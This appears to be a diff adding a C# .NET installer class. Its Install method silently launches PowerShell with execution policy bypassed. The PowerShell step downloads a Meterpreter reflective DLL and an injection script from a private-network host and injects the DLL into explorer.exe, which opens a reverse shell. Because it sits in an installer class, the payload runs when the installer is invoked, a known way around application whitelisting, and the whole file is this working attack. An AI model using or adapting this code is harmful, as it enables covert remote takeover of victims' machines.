@@ -1,0 +1,59 @@
+using System;
+using System.Collections;
+using System.ComponentModel;
+using System.Configuration.Install;
+using System.Diagnostics;
+
+namespace PowerShellExecutor
+{
+    [RunInstaller(true)]
+    public class PowerShellInstaller : Installer
+    {
+        public override void Install(IDictionary stateSaver)
+        {
+            base.Install(stateSaver);
+
+            // PowerShell command to download and inject Meterpreter reflective DLL reverse shell
+            string cmd = @"
+$bytes = (New-Object System.Net.WebClient).DownloadData('http://192.168.45.201/met.dll');
+IEX (New-Object System.Net.WebClient).DownloadString('http://192.168.45.201/Invoke-ReflectivePEInjection.ps1');
+$procid = (Get-Process -Name explorer).Id;
+Invoke-ReflectivePEInjection -PEBytes $bytes -ProcId $procid
+";
+
+            ProcessStartInfo psi = new ProcessStartInfo
+            {
+                FileName = "powershell.exe",
+                Arguments = $"-NoProfile -ExecutionPolicy Bypass -Command \"{cmd}\"",
+                RedirectStandardOutput = true,
+                RedirectStandardError = true,
+                UseShellExecute = false,
+                CreateNoWindow = true
+            };
+
+            try
+            {
+                using (Process psProcess = Process.Start(psi))
+                {
+                    string output = psProcess.StandardOutput.ReadToEnd();
+                    string errors = psProcess.StandardError.ReadToEnd();
+
+                    psProcess.WaitForExit();
+
+                    Console.WriteLine("PowerShell Output:");
+                    Console.WriteLine(output);
+
+                    if (!string.IsNullOrEmpty(errors))
+                    {
+                        Console.WriteLine("PowerShell Errors:");
+                        Console.WriteLine(errors);
+                    }
+                }
+            }
+            catch (Exception ex)
+            {
+                Console.WriteLine("Error running PowerShell command: " + ex.Message);
+            }
+        }
+    }
+}
